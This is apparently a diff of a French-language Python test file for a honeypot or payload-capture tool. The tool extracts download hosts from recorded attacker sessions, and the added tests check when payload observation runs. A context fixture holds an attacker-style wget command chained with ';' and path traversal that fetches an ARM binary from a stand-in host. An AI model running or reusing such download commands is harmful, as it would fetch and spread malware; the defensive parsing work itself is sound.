@@ -74,3 +74,37 @@ def test_urls_de_la_session():
                           {"commande": "wget http://h/../..;ftp://f.example/m.arm7 http://1.2.3.4:99999/z"}]}
     assert passage._charges_de_session(info) == [("119.187.230.195", 52039, "i"), ("ex.am-ple.net", 443, "b.sh"),
                                                   ("f.example", 21, "m.arm7")]
+
+
+class _Clone:
+    def __init__(self, restant):
+        self._r = restant
+
+    def restant(self):
+        return self._r
+
+
+class _Veille:
+    def __init__(self):
+        self.n = 0
+
+    def verifier(self):
+        self.n += 1
+
+
+def test_observation_seulement_avec_charge(monkeypatch):
+    monkeypatch.setattr(passage, "OBSERVATION_APRES_REJEU", 0.3)
+    v = _Veille()
+    r: dict = {"catalogue": []}
+    passage._observer_charge(r, _Clone(300), v)
+    assert v.n == 0 and "observation_charge" not in r
+    r = {"catalogue": [{"nom": "i"}]}
+    passage._observer_charge(r, _Clone(300), v)
+    assert v.n >= 1 and r["observation_charge"] is True
+
+
+def test_observation_garde_la_reserve_du_redemarrage(monkeypatch):
+    v = _Veille()
+    r = {"catalogue": [{"nom": "i"}]}
+    passage._observer_charge(r, _Clone(passage.RESERVE_REDEMARRAGE - 5), v)  # plus de marge : aucune attente
+    assert v.n == 0
